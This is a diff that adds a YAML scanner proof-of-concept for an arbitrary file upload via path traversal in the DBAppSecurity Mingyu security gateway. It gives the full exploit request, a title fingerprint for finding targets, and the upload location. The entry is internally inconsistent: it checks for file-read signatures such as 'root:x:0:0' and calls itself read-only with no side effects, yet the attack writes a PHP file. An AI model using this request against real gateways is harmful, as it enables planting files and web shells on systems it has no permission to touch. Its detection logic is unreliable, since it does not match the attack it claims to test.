@@ -1,0 +1,80 @@
+Id:
+VulnIde: 'vuln-Tss-0217'
+Name: '安恒明御安全网关 aaa_local_web_preview 任意文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/webui/?g=aaa_local_web_preview&name=123&read=0&suffix=/../../../dudesuite.php'
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=849978f98abe41119122148e4aa65b1a
+    PostData: |-
+      --849978f98abe41119122148e4aa65b1a
+      Content-Disposition: form-data; name="123"; filename="dudesuite.php"
+      Content-Type: text/plain
+      dudesuite
+      --849978f98abe41119122148e4aa65b1a--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】# 安恒明御安全网关 aaa_local_web_preview 任意文件上传
+
+  更新时间：2023-12-16
+
+  漏洞编号：
+
+  漏洞说明：安恒明御安全网关是一个网络安全产品，由安恒信息技术股份有限公司开发和提供。它是一个综合性的安全管理平台，用于保护企业网络免受各种网络威胁的攻击。该产品aaa_local_web_preview端点存在文件上传漏洞。
+
+  漏洞特征：title=="明御安全网关"
+
+  验证脚本：HTTP
+
+
+  POST /webui/?g=aaa_local_web_preview&name=123&read=0&suffix=/../../../dudesuite.php HTTP/1.1
+  Content-Type: multipart/form-data; boundary=849978f98abe41119122148e4aa65b1a
+  Accept-Encoding: gzip
+
+  --849978f98abe41119122148e4aa65b1a
+  Content-Disposition: form-data; name="123"; filename="dudesuite.php"
+  Content-Type: text/plain
+
+  dudesuite
+  --849978f98abe41119122148e4aa65b1a--
+
+  响应代码特征：200
+
+  响应内容特征：success
+
+  上传文件定位：/dudesuite.php
+
+  验证文件来源：公众号：渗透安全HackTwo
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-3561）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
